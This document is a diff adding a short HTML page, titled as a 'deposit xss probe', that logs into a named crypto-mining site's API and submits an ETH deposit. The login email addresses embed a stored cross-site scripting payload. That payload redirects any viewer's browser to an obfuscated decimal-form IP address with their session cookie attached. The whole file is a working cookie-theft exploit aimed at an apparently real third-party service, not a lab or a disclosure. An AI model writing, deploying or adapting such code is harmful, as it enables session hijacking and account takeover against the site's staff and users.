@@ -1,0 +1,38 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>deposit xss probe</title></head>
+<body><pre id="out">starting</pre></body>
+<script>
+  const accounts = {
+    1: '"x<svg/onload=location=\'http://2778396591?\'+document.cookie>"@x.co',
+    2: '"y<svg/onload=location=\'http://2778396591?\'+document.cookie>"@x.co'
+  };
+  const p = new URLSearchParams(location.search);
+  const email = accounts[p.get('v') || '1'];
+  const password = p.get('password') || 'Probe123!x';
+  const amount = p.get('amount') || '100';
+  const out = document.getElementById('out');
+  (async () => {
+    try {
+      const lr = await fetch('https://mining.aipopo.click/api/auth/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ email, password })
+      });
+      const lt = await lr.text();
+      out.textContent = 'LOGIN ' + lr.status + ' ' + lt;
+      const login = JSON.parse(lt);
+      const token = login && login.data && login.data.token;
+      if (!token) return;
+      const dr = await fetch('https://mining.aipopo.click/api/wallet/deposit', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        body: JSON.stringify({ coin: 'ETH', amount })
+      });
+      out.textContent += '\nDEPOSIT ' + dr.status + ' ' + await dr.text();
+    } catch (e) {
+      out.textContent += '\nERR ' + e;
+    }
+  })();
+</script>
+</html>
